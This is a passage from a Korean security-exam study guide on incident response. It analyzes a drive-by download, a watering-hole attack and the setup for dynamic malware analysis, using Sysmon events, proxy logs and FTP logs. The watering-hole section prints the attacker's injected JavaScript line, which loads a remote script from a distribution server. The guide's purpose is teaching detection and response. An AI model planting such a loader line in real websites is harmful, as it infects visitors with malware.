+2026-12-08 01:12:03.250  11  C:\Program Files\Internet Explorer\iexplore.exe  파일 생성 C:\Users\kim\AppData\Local\Temp\update.exe
+2026-12-08 01:12:03.610   1  C:\Users\kim\AppData\Local\Temp\update.exe      프로세스 생성, 부모 iexplore.exe
+2026-12-08 01:12:04.020  11  C:\Users\kim\AppData\Local\Temp\update.exe      파일 생성 C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe
+2026-12-08 01:12:04.115  13  C:\Users\kim\AppData\Local\Temp\update.exe      값 설정 HKU\S-1-5-21-…-1104\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate
+2026-12-08 01:12:04.300   1  C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe  프로세스 생성, 부모 update.exe
+2026-12-08 01:13:04.001   3  C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe  TCP 10.10.5.23:50122 → 10.10.1.5:3128</code></pre>
+
+<p>Get-WinEvent로 뽑은 Sysmon 이벤트를 한 줄씩 줄여 적었다. ID 1은 프로세스 생성, 3은 네트워크 연결, 11은 파일 생성, 13은 레지스트리 값 설정이다.</p>
+
+<ul>
+<li><strong>1~2행</strong>: 브라우저 프로세스가 임시 폴더에 실행 파일을 만들고, 그 파일이 <strong>브라우저를 부모로</strong> 실행됐다. 사용자가 내려받아 더블클릭했다면 부모는 탐색기(explorer.exe)다. 브라우저가 직접 실행 파일을 띄운 것은 취약점 공격으로 브라우저의 실행 흐름이 넘어간 근거다. UTC 01:12:03은 KST 10:12:03, 프록시 로그 5행(+3.1초)과 맞는다.</li>
+<li><strong>3행</strong>: 자신을 <code>svchost.exe</code>라는 이름으로 사용자 프로필 아래에 복사한다. 진짜 svchost.exe는 <code>C:\Windows\System32</code>에만 있다. 이름이 아니라 경로로 판단한다.</li>
+<li><strong>4행</strong>: 사용자 Run 키에 그 경로를 등록한다. 로그온할 때마다 다시 실행되는 지속성 장치다. Sysmon은 HKCU를 <code>HKU\사용자SID</code>로 적는다.</li>
+<li><strong>6행</strong>: 위장 svchost가 밖으로 나가려고 연결을 연다. 목적지가 프록시(10.10.1.5:3128)로 찍힌 것은 이 회사가 명시적 프록시를 쓰기 때문이다. 실제 목적지는 프록시 로그 6행(10:13:04, 같은 순간)에서 확인한다. 단말 기록과 프록시 기록을 시각으로 이어야 하는 이유다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" xmlns="http://www.w3.org/2000/svg"><title>PC-23에서 일어난 감염 연쇄</title><defs><marker id="k18m16" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="20" width="150" height="56" rx="6" class="bx-plain"/><text x="85" y="44" class="t-c t-b">iexplore.exe</text><text x="85" y="64" class="t-c t-s">취약한 브라우저</text>
+<rect x="195" y="20" width="160" height="56" rx="6" class="bx-cipher"/><text x="275" y="44" class="t-c t-b">update.exe</text><text x="275" y="64" class="t-c t-s">Temp, 부모=브라우저</text>
+<rect x="390" y="20" width="160" height="56" rx="6" class="bx-cipher"/><text x="470" y="44" class="t-c t-b">svchost.exe</text><text x="470" y="64" class="t-c t-s">Roaming 아래 위장</text>
+<rect x="585" y="20" width="125" height="56" rx="6" class="bx-cipher"/><text x="647" y="44" class="t-c t-b">C&amp;C</text><text x="647" y="64" class="t-c t-s">약 60초 주기</text>
+<path d="M160 48 L193 48" class="ln-bad" marker-end="url(#k18m16)"/><path d="M355 48 L388 48" class="ln-bad" marker-end="url(#k18m16)"/><path d="M550 48 L583 48" class="ln-bad" marker-end="url(#k18m16)"/>
+<rect x="195" y="110" width="355" height="44" rx="6" class="bx-key"/><text x="372" y="130" class="t-c t-sk">HKCU\…\CurrentVersion\Run\WindowsUpdate</text><text x="372" y="147" class="t-c t-sk">= …\Roaming\Microsoft\Windows\svchost.exe</text>
+<path d="M275 76 L275 110" class="ln-bad" marker-end="url(#k18m16)"/>
+<path d="M470 154 L470 180 L470 180" class="ln-dash"/>
+<text x="470" y="200" class="t-c t-s">재부팅·로그온 때마다 다시 실행</text>
+<text x="85" y="110" class="t-c t-s">Sysmon 11 → 1</text>
+<text x="647" y="110" class="t-c t-s">Sysmon 3</text>
+<text x="360" y="222" class="t-c t-s">근절 = 프로세스 종료 + 파일 2개 + Run 값 + (같은 지표가 있는 다른 PC)</text>
+</svg>
+<figcaption><b>그림 K18-13</b> PC-23의 감염 연쇄. 위 줄은 프로세스의 부모·자식 관계, 가운데는 지속성 장치다. 브라우저 → 임시 폴더 실행 파일이라는 부모·자식 관계가 드라이브 바이 다운로드의 호스트 쪽 결정적 근거다.</figcaption>
+</figure>
+
+<h3>범위 확인: 같은 연쇄를 탄 PC가 또 있나</h3>
+
+<pre><code># grep -E '198\.51\.100\.77|cnt\.example\.net|cdn-upd\.example\.net' /var/log/squid/access.log | awk '{print $3, $7}' | sort | uniq -c
+      1 10.10.5.23 http://198.51.100.77/d/update.jpg
+      1 10.10.5.23 http://198.51.100.77/q/f.bin
+      1 10.10.5.23 http://198.51.100.77/q/land.php
+     58 10.10.5.23 http://cdn-upd.example.net/gate.php
+      1 10.10.5.23 http://cnt.example.net/c.php?id=77
+      1 10.10.7.41 http://198.51.100.77/q/land.php
+      1 10.10.7.41 http://cnt.example.net/c.php?id=77
+      1 10.10.9.12 http://198.51.100.77/d/update.jpg
+      1 10.10.9.12 http://198.51.100.77/q/f.bin
+      1 10.10.9.12 http://198.51.100.77/q/land.php
+     41 10.10.9.12 http://cdn-upd.example.net/gate.php
+      1 10.10.9.12 http://cnt.example.net/c.php?id=77</code></pre>
+
+<figure class="fig">
+<svg viewBox="0 0 720 220" role="img" xmlns="http://www.w3.org/2000/svg"><title>지표 검색으로 나눈 PC 세 대의 상태</title><defs></defs>
+<text x="10" y="20" class="t-b">연쇄의 어디까지 갔나</text>
+<text x="215" y="46" class="t-c t-s">② 리다이렉트</text><text x="320" y="46" class="t-c t-s">③ 랜딩</text><text x="425" y="46" class="t-c t-s">④⑤ 공격·파일</text><text x="530" y="46" class="t-c t-s">⑥ 비콘</text><text x="640" y="46" class="t-c t-b">판정</text>
+<text x="20" y="84" class="t-b">10.10.5.23</text><rect x="170" y="64" width="90" height="30" rx="4" class="bx-cipher"/><text x="215" y="84" class="t-c t-sk">있음</text><rect x="275" y="64" width="90" height="30" rx="4" class="bx-cipher"/><text x="320" y="84" class="t-c t-sk">있음</text><rect x="380" y="64" width="90" height="30" rx="4" class="bx-cipher"/><text x="425" y="84" class="t-c t-sk">있음</text><rect x="485" y="64" width="90" height="30" rx="4" class="bx-cipher"/><text x="530" y="84" class="t-c t-sk">58회</text><text x="640" y="84" class="t-c t-bad">감염</text>
+<text x="20" y="128" class="t-b">10.10.9.12</text><rect x="170" y="108" width="90" height="30" rx="4" class="bx-cipher"/><text x="215" y="128" class="t-c t-sk">있음</text><rect x="275" y="108" width="90" height="30" rx="4" class="bx-cipher"/><text x="320" y="128" class="t-c t-sk">있음</text><rect x="380" y="108" width="90" height="30" rx="4" class="bx-cipher"/><text x="425" y="128" class="t-c t-sk">있음</text><rect x="485" y="108" width="90" height="30" rx="4" class="bx-cipher"/><text x="530" y="128" class="t-c t-sk">41회</text><text x="640" y="128" class="t-c t-bad">감염</text>
+<text x="20" y="172" class="t-b">10.10.7.41</text><rect x="170" y="152" width="90" height="30" rx="4" class="bx-cipher"/><text x="215" y="172" class="t-c t-sk">있음</text><rect x="275" y="152" width="90" height="30" rx="4" class="bx-cipher"/><text x="320" y="172" class="t-c t-sk">있음</text><rect x="380" y="152" width="90" height="30" rx="4" class="bx-proc"/><rect x="485" y="152" width="90" height="30" rx="4" class="bx-proc"/><text x="425" y="172" class="t-c t-sk">없음</text><text x="530" y="172" class="t-c t-sk">없음</text><text x="640" y="172" class="t-c t-b">노출</text>
+<text x="360" y="208" class="t-c t-s">10.10.9.12는 백신 경보가 없었다. 경보가 아니라 지표 검색으로 찾은 감염이다.</text>
+</svg>
+<figcaption><b>그림 K18-14</b> 프록시 로그 검색으로 나눈 상태. 랜딩까지만 갔다면 공격 코드를 받지 않은 것이므로 "노출"로 두고 PC 점검만 한다. 공격 코드와 실행 파일을 받고 비콘까지 있으면 "감염"으로 격리한다.</figcaption>
+</figure>
+
+<ul>
+<li><code>awk '{print $3, $7}'</code>: 셋째 열(클라이언트 IP)과 일곱째 열(URL)만 뽑는다. <code>sort | uniq -c</code>로 같은 줄을 세면 PC별 진행 단계가 한눈에 보인다.</li>
+<li>10.10.7.41은 랜딩 페이지까지만 갔다. 브라우저가 패치돼 있어 익스플로잇 킷이 맞는 공격 코드를 찾지 못했거나 공격을 포기한 경우다. 패치의 효과가 로그에 드러난 사례다.</li>
+<li>10.10.9.12는 경보 없이 41회 비콘을 보냈다. 경보가 난 한 대만 처리하고 닫으면 이 PC를 놓친다.</li>
+</ul>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>단계</th><th>할 일</th></tr></thead>
+<tbody>
+<tr><td>격리</td><td>감염 PC 두 대 네트워크 분리. 프록시·DNS·방화벽에서 198.51.100.77, cdn-upd.example.net(198.51.100.23), cnt.example.net 차단</td></tr>
+<tr><td>증거 보존</td><td>메모리, 악성 파일 두 개와 해시, Sysmon·보안 로그, 프록시 로그 사본</td></tr>
+<tr><td>근절·복구</td><td>위장 svchost.exe 프로세스 종료, 파일·Run 값 삭제 또는 PC 재설치(사용자 권한 감염이라도 추가 내려받기 여부를 다 알 수 없으면 재설치가 안전). 사용자 계정 암호 교체(키로깅 가능성)</td></tr>
+<tr><td>통보</td><td>경유지 운영자(news.example.com)에게 변조 사실 통보. 경유지를 우리가 고칠 수는 없다. 필요하면 침해사고 신고 기관에 신고</td></tr>
+<tr><td>재발 방지</td><td>브라우저·플러그인 패치 관리, 지원이 끝난 플러그인과 구형 브라우저 제거, 실행 파일 내려받기 차단 정책(Content-Type 기준), 사용자 계정의 관리자 권한 제거</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="deep"><strong>심화 — HTTPS 시대의 프록시 로그</strong>
+<p>위 예는 평문 HTTP라 경로까지 보였다. 연쇄가 HTTPS라면 TLS 복호화(Decryption)를 하지 않는 프록시는 <code>CONNECT cnt.example.net:443</code>처럼 호스트와 포트, 주고받은 바이트 수만 남긴다(Squid의 결과 코드는 <code>TCP_TUNNEL/200</code>). 경로·Content-Type이 사라지므로 연쇄를 이을 단서가 줄어든다. 그때는 시각 간격(방문 직후 몇 초 안에 낯선 도메인 여러 개), DNS 질의 로그, TLS 핸드셰이크의 SNI(Server Name Indication, 접속하려는 호스트 이름) 기록, 단말의 EDR 기록을 엮는다. TLS 검사(복호화) 프록시를 두면 경로까지 볼 수 있지만, 개인정보·금융 사이트 예외 같은 정책 결정이 따라온다.</p>
+</div>
+
+<div class="tip"><strong>답안 쓰는 법 — 드라이브 바이 다운로드</strong>
+<ul>
+<li>판정 근거 세 가지를 쓴다: ① 정상 사이트 방문 직후 사용자가 요청하지 않은 도메인으로의 연쇄 요청(리다이렉트), ② 수 초 안에 끝난 실행 파일 내려받기(확장자 위장), ③ 브라우저가 부모인 실행 파일 실행.</li>
+<li>용어: 경유지(변조된 정상 사이트) — 유포지(악성코드·공격 코드를 내려 주는 곳) — 익스플로잇 킷(환경 확인 후 맞는 공격 코드 선택) — C&amp;C.</li>
+<li>근본 대책은 "사용자 교육"이 아니라 <strong>패치 관리</strong>다. 사용자는 클릭하지 않았다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>경유지(news.example.com)를 "악성 사이트"로 차단 목록(Denylist)에 올리고 끝낸다. 경유지는 피해자이고 곧 치료될 수 있다. 끝까지 남는 것은 유포지와 C&amp;C다.</li>
+<li>파일명 <code>update.jpg</code>를 보고 이미지라고 쓴다. Content-Type, 크기, 파일 첫 바이트(MZ)로 판단한다.</li>
+<li>Squid 로그 첫 열을 "처리 시간"으로 읽는다. 첫 열은 유닉스 시각이고, 둘째 열이 밀리초 단위 처리 시간이다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 6 -->
+<h2 id="s6">6. 시나리오 ④ 워터링 홀</h2>
+
+<p>워터링 홀(Watering Hole)은 공격 대상 집단이 자주 방문하는 웹사이트를 골라 미리 변조해 두고, 표적이 찾아와 감염되기를 기다리는 표적형 공격이다. 사자가 물웅덩이(watering hole) 옆에서 사냥감을 기다리는 데서 나온 이름이다. 감염 자체는 대개 5절의 드라이브 바이 다운로드로 일어난다. 차이는 <strong>누구를 노리느냐</strong>다. 워터링 홀은 특정 산업·기관 사람들이 반드시 들르는 사이트를 노리고, 흔히 표적 조직에서 온 방문자에게만 공격 코드를 준다. 그래서 지능형 지속 위협(APT, Advanced Persistent Threat)의 침투 수단으로 쓰이고, 외부 검사에서는 "깨끗하다"는 결과가 나오기 쉽다.</p>
+
+<h3>상황</h3>
+
+<p>12월 8일, 연구소 R&amp;D팀 PC 세 대에서 이틀 사이에 EDR 경보가 났다. 세 사용자의 공통점은 업계 협회 사이트(assoc.example.org)를 방문했다는 것이다. 회사가 의뢰한 외부 점검 업체는 그 사이트를 검사하고 "악성코드 없음"이라고 회신했다. 회사의 인터넷 출구 공인 IP(Public IP Address) 대역은 192.0.2.0/24다.</p>
+
+<h3>증거 ① 표적 조직 쪽: 프록시 로그</h3>
+
+<pre><code>1 1796607072.208     96 10.20.3.14 TCP_MISS/200 18233 GET http://assoc.example.org/js/common.js - HIER_DIRECT/203.0.113.30 application/javascript
+2 1796607072.415    143 10.20.3.14 TCP_MISS/200 41233 GET http://198.51.100.88/jq/jquery-ui.min.js - HIER_DIRECT/198.51.100.88 application/javascript
+3 1796607074.902    522 10.20.3.14 TCP_MISS/200 188416 GET http://198.51.100.88/jq/ui.dat - HIER_DIRECT/198.51.100.88 application/octet-stream</code></pre>
+
+<ul>
+<li><strong>1행</strong>: 2026-12-07 10:31:12 KST, 협회 사이트의 공통 스크립트 파일을 받았다. 18,233바이트.</li>
+<li><strong>2행</strong>: 0.2초 뒤 협회와 상관없는 IP에서 널리 쓰는 라이브러리 이름의 파일을 받았다. 정상 jQuery UI라면 공식 배포처나 협회 자체 서버에서 받는 것이 보통이다. 41,233바이트.</li>
+<li><strong>3행</strong>: 이어서 같은 IP에서 이진 파일 188KB. 감염 단계다.</li>
+</ul>
+
+<pre><code>$ curl -s -o /dev/null -w '%{http_code} %{size_download}\n' http://198.51.100.88/jq/jquery-ui.min.js
+200 0</code></pre>
+
+<ul>
+<li>회사 밖 분석 환경(다른 공인 IP)에서 같은 주소를 요청했다. <code>-o /dev/null</code>로 본문은 버리고 <code>-w</code>로 상태 코드와 받은 바이트 수만 찍는다. 200 응답에 <strong>0바이트</strong>다.</li>
+<li>회사 IP에서는 41,233바이트, 밖에서는 0바이트. 유포 서버가 <strong>요청한 곳의 IP를 보고 골라서</strong> 공격 코드를 준다. 외부 점검 업체가 아무것도 찾지 못한 이유다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" xmlns="http://www.w3.org/2000/svg"><title>워터링 홀의 선별 전달</title><defs><marker id="k18m17" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m18" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="20" width="160" height="50" rx="6" class="bx-plain"/><text x="90" y="42" class="t-c t-b">표적 회사 직원</text><text x="90" y="60" class="t-c t-s">출발지 192.0.2.x</text>
+<rect x="10" y="120" width="160" height="50" rx="6" class="bx-plain"/><text x="90" y="142" class="t-c t-b">일반 방문자</text><text x="90" y="160" class="t-c t-s">다른 IP</text>
+<rect x="10" y="220" width="160" height="50" rx="6" class="bx-plain"/><text x="90" y="242" class="t-c t-b">외부 점검 업체</text><text x="90" y="260" class="t-c t-s">분석 환경 IP</text>
+<rect x="230" y="105" width="160" height="80" rx="8" class="bx-note"/><text x="310" y="130" class="t-c t-b">협회 사이트</text><text x="310" y="150" class="t-c t-s">common.js 끝에</text><text x="310" y="168" class="t-c t-s">외부 스크립트 한 줄</text>
+<path d="M170 45 L228 125" class="ln" marker-end="url(#k18m17)"/><path d="M170 145 L228 145" class="ln" marker-end="url(#k18m17)"/><path d="M170 245 L228 165" class="ln" marker-end="url(#k18m17)"/>
+<rect x="450" y="105" width="120" height="80" rx="8" class="bx-cipher"/><text x="510" y="130" class="t-c t-b">유포 서버</text><text x="510" y="150" class="t-c t-s">198.51.100.88</text><text x="510" y="168" class="t-c t-sb">출발지 IP 검사</text>
+<path d="M390 145 L448 145" class="ln" marker-end="url(#k18m17)"/>
+<rect x="610" y="20" width="100" height="50" rx="6" class="bx-cipher"/><text x="660" y="42" class="t-c t-b">공격 코드</text><text x="660" y="60" class="t-c t-s">41,233B → 감염</text>
+<rect x="610" y="120" width="100" height="50" rx="6" class="bx-proc"/><text x="660" y="142" class="t-c t-b">빈 응답</text><text x="660" y="160" class="t-c t-s">0B → 정상</text>
+<rect x="610" y="220" width="100" height="50" rx="6" class="bx-proc"/><text x="660" y="242" class="t-c t-b">빈 응답</text><text x="660" y="260" class="t-c t-s">0B → "깨끗함"</text>
+<path d="M570 125 L608 50" class="ln-bad" marker-end="url(#k18m18)"/><path d="M570 145 L608 145" class="ln" marker-end="url(#k18m17)"/><path d="M570 165 L608 240" class="ln" marker-end="url(#k18m17)"/>
+<text x="360" y="292" class="t-c t-s">같은 페이지, 같은 스크립트 주소인데 받는 내용이 출발지에 따라 다르다</text>
+</svg>
+<figcaption><b>그림 K18-15</b> 워터링 홀의 선별 전달. 표적 조직의 IP 대역(또는 특정 브라우저 언어·사용자 에이전트)에만 공격 코드를 주고 나머지에는 빈 응답을 준다. 노출을 줄여 오래 들키지 않으려는 것이다.</figcaption>
+</figure>
+
+<h3>증거 ② 경유지 쪽: 협회 사이트 운영자의 협조</h3>
+
+<p>회사는 협회에 변조 사실을 알리고, 협회 운영자는 자기 서버를 조사했다.</p>
+
+<pre><code>$ diff &lt;(git show HEAD:js/common.js) /var/www/html/js/common.js
+412a413
+&gt; (function(){var s=document.createElement('script');s.src='//198.51.100.88/jq/jquery-ui.min.js';document.head.appendChild(s);})();
+$ grep 'webadmin' /var/log/vsftpd.log | grep -E 'LOGIN|UPLOAD' | tail -3
+Thu Dec  3 17:40:05 2026 [pid 2210] [webadmin] OK LOGIN: Client "203.0.113.40"
+Mon Dec  7 02:14:20 2026 [pid 3311] [webadmin] OK LOGIN: Client "203.0.113.99"
+Mon Dec  7 02:14:33 2026 [pid 3311] [webadmin] OK UPLOAD: Client "203.0.113.99", "/var/www/html/js/common.js", 18233 bytes, 412.50Kbyte/sec
+$ grep 'common.js' /var/log/xferlog
+Mon Dec  7 02:14:33 2026 1 203.0.113.99 18233 /var/www/html/js/common.js b _ i r webadmin ftp 0 * c</code></pre>
+
+<ul>
+<li><strong>diff</strong>: 저장소(git)의 원본과 서버의 실제 파일을 비교했다. <code>412a413</code>은 "원본 412행 뒤에 서버 파일의 413행이 추가됨"이다. 추가된 한 줄은 페이지가 열릴 때 <code>script</code> 요소를 만들어 유포 서버의 스크립트를 불러온다. <code>//</code>로 시작하는 주소는 현재 페이지와 같은 프로토콜(http 또는 https)을 쓰라는 뜻이다.</li>
+<li><strong>vsftpd(Very Secure FTP Daemon) 로그</strong>: 평소 협회 사무실 IP(203.0.113.40)에서 업무 시간에 로그인하던 webadmin 계정이 12월 7일 새벽 2시에 처음 보는 IP(203.0.113.99)로 로그인했다. 앞선 로그인 실패가 없으므로 무차별 대입이 아니라 <strong>이미 알고 있는 암호</strong>로 들어왔다. FTP는 암호를 평문으로 보내므로 도청, 운영자 PC의 악성코드, 다른 사이트와의 암호 재사용 등을 원인 후보로 조사한다.</li>
+<li><strong>xferlog</strong>: 열 순서는 시각, 전송 시간(초), 원격 호스트, 바이트 수, 파일 이름, 전송 형식(b 이진), 특수 처리(_ 없음), 방향(i 들어옴 = 업로드), 접근 방식(r 실계정), 사용자 이름, 서비스, 인증 방식(0 없음), 인증된 사용자 ID(*), 완료 상태(c 완료)다. 크기 18,233바이트가 표적 조직 프록시 로그 1행의 크기와 같다. 변조된 파일이 그대로 방문자에게 나갔다는 연결 고리다. xferlog 형식은 <a href="../../pilgi/vol2-concepts/s17-logs-audit-tools-concept.html#s4">필기 SECTION 17의 4절</a>에 있다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" xmlns="http://www.w3.org/2000/svg"><title>워터링 홀 사고의 양쪽 타임라인</title><defs></defs>
+<text x="10" y="20" class="t-b">경유지(협회) 쪽</text>
+<text x="10" y="186" class="t-b">표적(회사) 쪽</text>
+<path d="M20 120 L700 120" class="ln-thin"/>
+<circle cx="70" cy="120" r="6" class="bx-plain"/><text x="70" y="146" class="t-c t-s">12-03</text>
+<rect x="15" y="40" width="110" height="50" rx="6" class="bx-plain"/><text x="70" y="62" class="t-c t-sk">평소 로그인</text><text x="70" y="80" class="t-c t-sk">사무실 IP</text>
+<circle cx="220" cy="120" r="6" class="bx-cipher"/><text x="220" y="146" class="t-c t-s">12-07 02:14</text>
+<rect x="150" y="40" width="140" height="50" rx="6" class="bx-cipher"/><text x="220" y="62" class="t-c t-sk">새 IP로 FTP 로그인</text><text x="220" y="80" class="t-c t-sk">common.js 업로드</text>
+<circle cx="370" cy="120" r="6" class="bx-cipher"/><text x="370" y="146" class="t-c t-s">12-07 10:31</text>
+<rect x="310" y="200" width="120" height="50" rx="6" class="bx-cipher"/><text x="370" y="222" class="t-c t-sk">직원 A 방문</text><text x="370" y="240" class="t-c t-sk">→ 감염</text>
+<circle cx="480" cy="120" r="6" class="bx-cipher"/><text x="480" y="146" class="t-c t-s">12-07 14:05</text>
+<rect x="440" y="200" width="80" height="50" rx="6" class="bx-cipher"/><text x="480" y="222" class="t-c t-sk">직원 B</text><text x="480" y="240" class="t-c t-sk">감염</text>
+<circle cx="580" cy="120" r="6" class="bx-cipher"/><text x="580" y="146" class="t-c t-s">12-08 09:20</text>
+<rect x="540" y="200" width="80" height="50" rx="6" class="bx-cipher"/><text x="580" y="222" class="t-c t-sk">직원 C</text><text x="580" y="240" class="t-c t-sk">감염</text>
+<circle cx="670" cy="120" r="6" class="bx-proc"/><text x="670" y="146" class="t-c t-s">12-08</text>
+<rect x="630" y="40" width="80" height="50" rx="6" class="bx-proc"/><text x="670" y="62" class="t-c t-sk">통보 후</text><text x="670" y="80" class="t-c t-sk">코드 제거</text>
+<path d="M70 90 L70 114" class="ln-dash"/><path d="M220 90 L220 114" class="ln-dash"/><path d="M370 154 L370 200" class="ln-dash"/><path d="M480 154 L480 200" class="ln-dash"/><path d="M580 154 L580 200" class="ln-dash"/><path d="M670 90 L670 114" class="ln-dash"/>
+<text x="360" y="284" class="t-c t-s">한쪽 기록만으로는 "언제 변조됐나"와 "누가 감염됐나"를 함께 알 수 없다</text>
+</svg>
+<figcaption><b>그림 K18-16</b> 경유지와 표적 양쪽의 기록을 한 시간축에 놓은 것. 변조(02:14)에서 첫 감염(10:31)까지 8시간, 출근 시간에 맞춰 표적이 찾아왔다.</figcaption>
+</figure>
+
+<h3>양쪽의 대응</h3>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>경유지(협회 사이트 운영자)</th><th>표적 조직(회사)</th></tr></thead>
+<tbody>
+<tr><td>즉시</td><td>삽입된 코드 제거, webadmin 암호 변경, 침입 IP 차단</td><td>감염 PC 격리, 198.51.100.88 차단, 같은 지표로 전 PC 검색</td></tr>
+<tr><td>원인 제거</td><td>평문 FTP 중단 → SFTP(SSH File Transfer Protocol)·배포 시스템으로 전환, 관리 접속을 허용 IP로 제한, 다른 웹 파일·계정 전수 점검</td><td>취약 브라우저·플러그인 패치, 감염 PC 재설치, 사용자 계정 암호 교체</td></tr>
+<tr><td>탐지 보강</td><td>정적 파일 무결성(Integrity) 감시(배포본 해시와 정기 비교), 관리 계정 로그인 위치 이상 경보</td><td>업무 관련 외부 사이트에서 제3의 IP로 이어지는 스크립트 요청 경보, EDR 규칙에 IoC 등록</td></tr>
+<tr><td>공유</td><td>회원사에 변조 기간(12-07 02:14 ~ 12-08) 공지</td><td>업계 정보공유 채널과 침해사고 신고 기관에 IoC 공유</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>드라이브 바이 다운로드</th><th>워터링 홀</th><th>스피어 피싱</th></tr></thead>
+<tbody>
+<tr><td>무엇을 가리키나</td><td>감염 방식(방문만으로 감염)</td><td>표적 선택 방식(표적이 찾아오는 곳을 노림)</td><td>전달 방식(표적에게 맞춤 메일을 보냄)</td></tr>
+<tr><td>공격자의 움직임</td><td>사이트를 가리지 않고 변조, 방문자 누구나</td><td>표적 집단이 가는 사이트만 골라 변조, 기다린다</td><td>표적을 찾아간다</td></tr>
+<tr><td>로그에서의 모습</td><td>방문 직후 낯선 도메인 연쇄, 실행 파일</td><td>같은 조직 여러 사람이 같은 사이트 경유로 감염, 외부 재현 실패</td><td>메일 수신 → 첨부 실행·링크 클릭</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="tip"><strong>답안 쓰는 법 — 워터링 홀</strong>
+<ul>
+<li>"워터링 홀로 판단한 근거": ① 감염자들이 같은 업계 사이트를 공통으로 방문, ② 그 사이트의 정상 파일에 외부 스크립트를 부르는 코드가 추가됨, ③ 유포 서버가 표적 조직 IP에만 공격 코드를 전달(외부에서는 0바이트).</li>
+<li>"외부 점검에서 왜 못 찾았나": "유포 서버가 출발지 IP로 방문자를 골라 표적 대역 외에는 빈 응답을 주었기 때문이다."</li>
+<li>대응은 양쪽을 나눠 쓴다. 표적 조직이 경유지를 직접 고칠 수는 없으므로 "통보·협조"가 들어가야 한다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>"워터링 홀과 드라이브 바이 다운로드 중 하나만 고르라"는 문제에서 근거 없이 고른다. 문제의 초점이 "표적 집단이 찾는 사이트를 노렸다"면 워터링 홀, "방문만으로 감염"이면 드라이브 바이 다운로드다.</li>
+<li>경유지 사이트의 웹 취약점만 찾는다. 이 사고처럼 관리 계정 탈취(FTP 평문 암호)로 파일을 바꾸는 경우가 많다. 웹 로그에 흔적이 없으면 FTP·SSH·관리 콘솔 로그를 본다.</li>
+<li>외부 재현이 안 된다고 "오탐"으로 결론 낸다. 선별 전달은 재현을 막으려는 설계다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 7 -->
+<h2 id="s7">7. 시나리오 ⑤ 악성코드 행위 분석</h2>
+
+<p>악성코드 행위 분석은 의심 파일을 격리된 환경에서 실제로 실행하고, 그동안 일어나는 프로세스·파일·레지스트리·네트워크 변화를 관찰해 기능과 침해 지표를 알아내는 동적 분석(Dynamic Analysis)이다. 파일을 실행하지 않고 해시·문자열·PE 구조·패킹(Packing)을 보는 정적 분석(Static Analysis)은 <a href="../../pilgi/vol2-concepts/s13-client-security-concept.html#s9">필기 SECTION 13의 9절</a>에 있다. 실기에서는 관찰 결과(변화 목록, 이벤트 기록, 패킷, 시스템 호출 추적)를 주고 "이 악성코드는 무엇을 하는가, 지속성은 무엇인가, 차단할 지표는 무엇인가"를 묻는다. 5절에서 확보한 update.exe를 분석해 본다.</p>
+
+<h3>분석 환경</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 280" role="img" xmlns="http://www.w3.org/2000/svg"><title>행위 분석 환경의 구성</title><defs><marker id="k18m19" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="10" width="520" height="220" rx="10" class="bx-note"/><text x="20" y="30" class="t-b">격리 네트워크(호스트 전용 가상망)</text>
+<rect x="30" y="50" width="230" height="160" rx="8" class="bx-plain"/><text x="145" y="74" class="t-c t-b">분석 VM(윈도우)</text>
+<rect x="45" y="88" width="200" height="30" rx="4" class="bx-cipher"/><text x="145" y="108" class="t-c t-sk">표본 update.exe 실행</text>
+<rect x="45" y="126" width="200" height="30" rx="4" class="bx-proc"/><text x="145" y="146" class="t-c t-sk">Sysmon · Process Monitor</text>
+<rect x="45" y="164" width="200" height="30" rx="4" class="bx-proc"/><text x="145" y="184" class="t-c t-sk">전후 스냅샷 비교(Regshot)</text>
+<rect x="300" y="50" width="210" height="70" rx="8" class="bx-proc"/><text x="405" y="76" class="t-c t-b">가짜 인터넷 VM</text><text x="405" y="98" class="t-c t-s">DNS·HTTP 응답 흉내</text>
+<rect x="300" y="140" width="210" height="70" rx="8" class="bx-proc"/><text x="405" y="166" class="t-c t-b">패킷 캡처</text><text x="405" y="188" class="t-c t-s">가상망 전체 기록</text>
+<path d="M260 100 L298 85" class="ln" marker-end="url(#k18m19)"/><path d="M260 160 L298 175" class="ln-dash"/>
+<rect x="570" y="40" width="140" height="70" rx="8" class="bx-cipher"/><text x="640" y="68" class="t-c t-b">실제 인터넷</text><text x="640" y="90" class="t-c t-s">사내망</text>
+<path d="M530 75 L570 75" class="ln-bad"/><text x="550" y="68" class="t-c t-bad">✕</text>
+<rect x="570" y="150" width="140" height="70" rx="8" class="bx-key"/><text x="640" y="178" class="t-c t-b">스냅샷</text><text x="640" y="200" class="t-c t-s">실행 전으로 복원</text>
+<text x="270" y="262" class="t-c t-s">실행 전 상태를 저장 → 실행·관찰 → 결과 반출 → 복원</text>
+</svg>
